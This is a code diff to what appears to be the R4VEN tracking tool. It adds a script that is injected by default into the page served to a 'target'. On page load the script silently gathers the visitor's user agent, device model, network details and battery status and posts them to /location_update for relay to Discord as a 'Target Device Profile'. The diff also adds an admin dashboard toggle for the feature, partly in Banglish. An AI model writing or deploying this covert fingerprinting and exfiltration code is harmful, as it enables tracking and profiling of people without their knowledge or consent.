@@ -229,6 +229,101 @@ window.__R4VEN_AUTO_HEIGHT__ = __R4VEN_AUTO_HEIGHT_CONFIG__;
 </script>"""
 
 
+_DEVICE_REPORT_SCRIPT = """<script id='r4ven-device-report'>
+window.__R4VEN_DEVICE_REPORT__ = __R4VEN_DEVICE_REPORT_CONFIG__;
+(function () {
+  var cfg = window.__R4VEN_DEVICE_REPORT__ || {};
+  if (!cfg.enabled) { return; }
+  var lines = [];
+  function add(list, label, value) {
+    if (value === null || value === undefined || value === '') { return; }
+    list.push(label + ': ' + String(value).replace(/`/g, "'"));
+  }
+  function modelFromUA(ua) {
+    var m = '';
+    if (/iPhone/.test(ua)) {
+      m = 'iPhone';
+      var ios = ua.match(/OS (\\d+[._]\\d+)/);
+      if (ios) { m += ' iOS ' + ios[1].replace(/_/g, '.'); }
+    } else if (/iPad/.test(ua)) { m = 'iPad'; }
+    else if (/Android/.test(ua)) {
+      m = 'Android';
+      var device = ua.match(/;\\s*([^;]+)\\s*Build/);
+      if (device) { m = device[1].trim(); }
+      var build = ua.match(/Build\\/([^;)]+)/);
+      if (build) { m += ' (' + build[1].trim() + ')'; }
+    }
+    return m;
+  }
+  function send() {
+    if (!lines.length) { return; }
+    var payload = {
+      username: 'R4VEN',
+      avatar_url: 'https://cdn.discordapp.com/attachments/746328746491117611/1053145270843613324/kisspng-black-hat-briefings-computer-icons-computer-virus-5b2fdfc3dc8499.6175504015298641319033.png',
+      embeds: [{
+        author: { name: 'Target Device Profile' },
+        title: 'Battery / network / device',
+        description: '```autohotkey\\n' + lines.join('\\n') + '\\n```',
+        color: 5763719
+      }]
+    };
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', '/location_update');
+    xhr.setRequestHeader('Content-type', 'application/json');
+    xhr.send(JSON.stringify(payload));
+  }
+  function collect() {
+    var ua = navigator.userAgent || '';
+    var uaData = navigator.userAgentData;
+    var platform = (uaData && uaData.platform) || navigator.platform || '';
+    var model = modelFromUA(ua);
+    var mobile = uaData && uaData.mobile !== undefined
+      ? uaData.mobile : /Mobile|Android|iPhone|iPad/i.test(ua);
+    add(lines, 'User agent', ua);
+    add(lines, 'Platform', platform);
+    add(lines, 'Mobile', mobile);
+    add(lines, 'Device name', model || platform || 'unknown');
+    add(lines, 'Device model', model || 'unknown (browser does not expose model)');
+    var con = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (con) {
+      add(lines, 'Network type', con.type || 'unknown');
+      add(lines, 'Effective network type', con.effectiveType);
+      add(lines, 'Downlink', con.downlink !== undefined ? con.downlink + ' Mb/s' : '');
+      add(lines, 'RTT', con.rtt !== undefined ? con.rtt + ' ms' : '');
+      add(lines, 'Save data', con.saveData);
+    } else {
+      add(lines, 'Network type', 'not supported by this browser');
+    }
+    var jobs = [];
+    if (typeof navigator.getBattery === 'function') {
+      jobs.push(navigator.getBattery().then(function (b) {
+        add(lines, 'Battery percentage', Math.round(b.level * 100) + '%');
+        add(lines, 'Charging status', b.charging ? 'charging' : 'not charging');
+        add(lines, 'Charging time', isFinite(b.chargingTime) ? b.chargingTime + ' s' : '—');
+        add(lines, 'Discharging time', isFinite(b.dischargingTime) ? b.dischargingTime + ' s' : '—');
+      }).catch(function () { add(lines, 'Battery', 'read failed'); }));
+    } else {
+      add(lines, 'Battery percentage', 'not supported by this browser');
+      add(lines, 'Charging status', 'not supported by this browser');
+    }
+    if (uaData && typeof uaData.getHighEntropyValues === 'function') {
+      jobs.push(uaData.getHighEntropyValues(
+        ['model', 'platform', 'platformVersion', 'architecture', 'bitness']
+      ).then(function (h) {
+        add(lines, 'UA-CH model', h.model);
+        add(lines, 'Platform version', h.platformVersion);
+        add(lines, 'Architecture', h.architecture);
+      }).catch(function () {}));
+    }
+    Promise.all(jobs).then(send, send);
+  }
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', collect);
+  } else { collect(); }
+})();
+</script>"""
+
+
 _RUNTIME_CONTROLLER = """<script id='r4ven-permission-control'>
 window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
 (function () {
@@ -431,6 +526,15 @@ def _apply_permissions(html_text: str, saved: dict[str, str]) -> str:
     return _insert_script(html_text, script)
 
 
+def _apply_device_report(html_text: str, saved: dict[str, str]) -> str:
+    """Report battery/network/device info to Discord via /location_update."""
+    if saved.get("device_report", "1") == "0":
+        return html_text
+    config = json.dumps({"enabled": True}).replace("</", "<\\/")
+    script = _DEVICE_REPORT_SCRIPT.replace("__R4VEN_DEVICE_REPORT_CONFIG__", config)
+    return _insert_script(html_text, script)
+
+
 def _apply_auto_height(html_text: str, saved: dict[str, str]) -> str:
     """Fit the preview iframe to the device screen; admin height is the cap."""
     enabled = saved.get("auto_height", "1") != "0"
@@ -500,7 +604,9 @@ def apply_preview(html_text: str) -> str:
             count=1,
             flags=re.IGNORECASE,
         )
-    return _apply_auto_height(_apply_permissions(html_text, saved), saved)
+    layered = _apply_permissions(html_text, saved)
+    layered = _apply_device_report(layered, saved)
+    return _apply_auto_height(layered, saved)
 
 
 # ── Auth helpers ──────────────────────────────────────────────────
@@ -638,6 +744,15 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset default</button></form></div>"
+    "<div class='card stack'><h2>Device profile report</h2>"
+    "<p class='sub'>Browser theke battery percentage, charging status, "
+    "network connection type, device name/model ar user agent Discord-e pathano hoy. "
+    "Browser-supported tatha-i pathano hoy (device name browser expose na korle UA "
+    "theke best-effort model dekha hoy).</p>"
+    "<form method='post' action='/admin/device'>"
+    "<input type='hidden' name='csrf' value='$csrf'>"
+    "<label for='dr'>Report</label><select id='dr' name='device_report'>$device_report_options</select>"
+    "<button type='submit'>Save</button></form></div>"
     "<div class='card stack'><h2>Auto iframe height</h2>"
     "<p class='sub'>Device screen-anusare iframe height auto adjust hoy — "
     "mobile/desktop/orientation change-eta nije fit hoy. Admin height (upore) "
@@ -926,6 +1041,11 @@ def _render_dashboard(message: str = "") -> str:
             str(perm["order"]),
         ),
         perm_delay=str(perm["delay"]),
+        device_report_options=_select_options(
+            ("1", "0"),
+            ("On — send to Discord", "Off — do not send"),
+            saved.get("device_report", "1"),
+        ),
         auto_height_options=_select_options(
             ("1", "0"),
             ("On — fit to device automatically", "Off — use fixed height above"),
@@ -1031,6 +1151,24 @@ def admin_permissions():
                       "%s, %s ms gap." % (config["order"], config["delay"]))
             message = "<div class='ok'>Permission priority saved ✅ — %s</div>" % html.escape(detail)
     except (OSError, ValueError) as exc:
+        message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
+    return _render_dashboard(message)
+
+
+@admin_bp.route("/admin/device", methods=["POST"])
+@login_required
+def admin_device():
+    if not _check_csrf():
+        return Response("Invalid CSRF token", status=400)
+    value = str(request.form.get("device_report", "")).strip()
+    if value not in ("0", "1"):
+        return _render_dashboard("<div class='err'>Device report setting vul.</div>")
+    try:
+        set_setting("device_report", value)
+        message = ("<div class='ok'>Device profile report on ✅ — page reload-e Discord-e pathano hobe.</div>"
+                   if value == "1" else
+                   "<div class='ok'>Device profile report off — ar pathano hobe na.</div>")
+    except OSError as exc:
         message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
     return _render_dashboard(message)
 
